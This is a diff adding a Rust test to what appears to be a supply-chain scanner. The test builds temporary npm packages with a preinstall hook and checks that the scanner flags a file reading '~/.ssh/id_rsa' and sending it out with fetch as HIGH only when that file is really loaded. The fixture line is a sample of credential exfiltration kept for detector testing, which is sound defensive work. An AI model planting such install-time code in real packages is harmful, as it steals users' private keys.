@@ -412,3 +412,19 @@ fn a_font_or_image_run_as_code_is_high() {
         assert!(c == code && out.contains("install-disguised-code") == (code == 1), "{cmd} {js}: {out}");
     }
 }
+
+#[test]
+fn files_only_named_in_package_json_are_not_high_unless_really_loaded() {
+    let egress = "fetch(u, read('~/.ssh/id_rsa'))";
+    let json = r#"{"name":"p","scripts":{"preinstall":"node pre.js",
+"run":"node dist/a.js --x"}}"#;
+    let level = |pre: &str, mid: &str| {
+        let d = tempfile::tempdir().unwrap();
+        pkg(d.path(), "p", json, &[("pre.js", pre), ("mid.js", mid), ("dist/a.js", egress)]);
+        let (_, out, _) = run(d.path(), &[]);
+        out.lines().find(|l| l.contains("install-credential-egress")).unwrap_or(&out).split(' ').next().unwrap().to_string()
+    };
+    assert_eq!(level("require('./package.json').version", ""), "MEDIUM");
+    // listed there too, but loaded for real by a longer route
+    assert_eq!(level("require('./package.json').version; require('./mid.js')", "require('./dist/a.js')"), "HIGH");
+}
